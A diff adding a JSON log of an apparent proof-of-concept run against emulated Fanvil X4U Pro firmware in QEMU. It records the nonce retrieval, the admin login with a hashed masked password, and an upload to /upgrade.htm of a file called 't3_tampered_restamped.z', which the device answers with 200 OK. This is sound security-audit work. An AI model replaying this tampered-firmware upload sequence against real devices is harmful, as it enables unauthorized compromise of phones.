@@ -1,0 +1,99 @@
+{
+  "tag": "B15-17-poc",
+  "host_port": 52941,
+  "qemu": "qemu-system-arm -name B15-17-poc -M virt,highmem=off -cpu cortex-a15 -m 512 -accel tcg -no-reboot -display none -monitor none -serial stdio -kernel /home/tangzhizhuo/datasets/kernels/arm_virt/vmlinuz-6.1.0-50-armmp -initrd /home/tangzhizhuo/FirmwareUpdateAudit/cve_reports/Fanvil/X4U_Pro__B15-17/_work/virt.cpio.gz -dtb /home/tangzhizhuo/FirmwareUpdateAudit/cve_reports/Fanvil/X4U_Pro__B15-17/_work/simplefb.dtb -append 'console=ttyAMA0,115200 rdinit=/init panic=1' -netdev user,id=n0,restrict=on,ipv6=off,net=192.168.1.0/24,host=192.168.1.2,dhcpstart=192.168.1.15,hostfwd=tcp:127.0.0.1:52941-192.168.1.15:80 -device virtio-net-device,netdev=n0 -device virtio-rng-device",
+  "steps": [
+    {
+      "name": "01_get_root_no_cookie",
+      "request": "GET /",
+      "status": "HTTP/1.0 200 OK",
+      "body_bytes": 19796,
+      "seconds": 17.8,
+      "head": "HTTP/1.0 200 OK\r\nServer: RapidLogic/1.1\r\nMIME-version: 1.0\r\nContent-type: text/html\r\nSet-Cookie: auth=0201a8c000000025; path=/",
+      "client_error": null,
+      "login_page": true,
+      "set_cookie": {
+        "auth": "0201a8c000000025"
+      }
+    },
+    {
+      "name": "02_get_nonce_v0",
+      "request": "GET /key==nonce [] HTTP/1.0 (cookie {'auth': '0201a8c000000025'})",
+      "status": "HTTP/1.0 404 Not Found",
+      "body_bytes": 56,
+      "seconds": 0.13,
+      "head": "HTTP/1.0 404 Not Found\r\nServer: RapidLogic/1.1\r\nMIME-version: 1.0\r\nContent-type: text/html",
+      "client_error": null,
+      "body_preview": "<HEAD><TITLE>404 Not Found</TITLE></HEAD>404 Not Found"
+    },
+    {
+      "name": "02_get_nonce_v1",
+      "request": "GET /key==nonce?now=1798480367741 [('Referer', 'http://127.0.0.1/'), ('Accept', '*/*')] HTTP/1.0 (cookie {'auth': '0201a8c000000025'})",
+      "status": "HTTP/1.0 404 Not Found",
+      "body_bytes": 56,
+      "seconds": 0.03,
+      "head": "HTTP/1.0 404 Not Found\r\nServer: RapidLogic/1.1\r\nMIME-version: 1.0\r\nContent-type: text/html",
+      "client_error": null,
+      "body_preview": "<HEAD><TITLE>404 Not Found</TITLE></HEAD>404 Not Found"
+    },
+    {
+      "name": "02_get_nonce_v2",
+      "request": "GET /key==nonce?now=1798480367741 [('Referer', 'http://127.0.0.1/'), ('Accept', '*/*')] HTTP/1.1 (cookie {'auth': '0201a8c000000027'})",
+      "status": "HTTP/1.1 200 OK",
+      "body_bytes": 16,
+      "seconds": 0.04,
+      "head": "HTTP/1.1 200 OK\r\nServer: Rapid Logic/1.1\r\nMIME-version: 1.0\r\nDate: Mon Dec 28 17:52:47 2026 GMT\r\nContent-Type: text/html\r\nContent-Length: 16\r\nSet-Cookie: auth=0201a8c000000027;",
+      "client_error": null,
+      "body_preview": "0201a8c000000027"
+    },
+    {
+      "name": "03_login",
+      "request": "POST / encoded=admin:md5(admin:*****:0201a8c000000027) (cookie {'auth': '0201a8c000000027'})",
+      "status": "HTTP/1.0 200 OK",
+      "body_bytes": 588,
+      "seconds": 0.5,
+      "head": "HTTP/1.0 200 OK\r\nServer: RapidLogic/1.1\r\nMIME-version: 1.0\r\nContent-type: text/html",
+      "client_error": null,
+      "cookie": {
+        "auth": "0201a8c000000027"
+      }
+    },
+    {
+      "name": "04_get_upgrade_page",
+      "request": "GET /upgrade.htm (cookie {'auth': '0201a8c000000027'})",
+      "status": "HTTP/1.0 200 OK",
+      "body_bytes": 32122,
+      "seconds": 0.12,
+      "head": "HTTP/1.0 200 OK\r\nServer: RapidLogic/1.1\r\nMIME-version: 1.0\r\nContent-type: text/html",
+      "client_error": null,
+      "has_upgrade_form": true,
+      "still_login_page": false
+    },
+    {
+      "name": "05_upload_t3_tampered_restamped",
+      "request": "POST /upgrade.htm multipart part \"System\" = t3_tampered_restamped.z (33665728 bytes body, sha256 0ecd29ca46e370805462734f275544f8070e1efdc8db4a234ac86d8c3ac97d54)",
+      "with_cookie": true,
+      "status": "HTTP/1.0 200 OK",
+      "body_bytes": 1448,
+      "seconds": 15.25,
+      "head": "HTTP/1.0 200 OK\r\nServer: RapidLogic/1.1\r\nMIME-version: 1.0\r\nContent-type: text/html",
+      "client_error": null,
+      "body_preview": "<!DOCTYPE html PUBLIC \"-//W3C//DTD XHTML 1.0 Transitional//EN\" \"http://www.w3.org/TR/xhtml1/DTD/xhtml1-transitional.dtd\">\r\n<html xmlns=\"http://www.w3.org/1999/xhtml\">\r\n<head>\r\n<meta http-equiv=Content-Type content=\"text/html; charset=utf-8\">\r\n<meta name=\"viewport\" content=\"width=device-width, initia"
+    },
+    {
+      "name": "06_upload_t1_vendor_no_cookie",
+      "request": "POST /upgrade.htm (no cookie)",
+      "with_cookie": false,
+      "status": "\n[client: ConnectionResetError(104, 'Connection reset by peer')]\n",
+      "body_bytes": 0,
+      "seconds": 0.15,
+      "head": "\n[client: ConnectionResetError(104, 'Connection reset by peer')]\n",
+      "client_error": "ConnectionResetError(104, 'Connection reset by peer')",
+      "body_preview": ""
+    }
+  ],
+  "qemu_pid": 2422992,
+  "rcS_done_s": 23.3,
+  "web_up_s": 41.1,
+  "qemu_exit": 0
+}
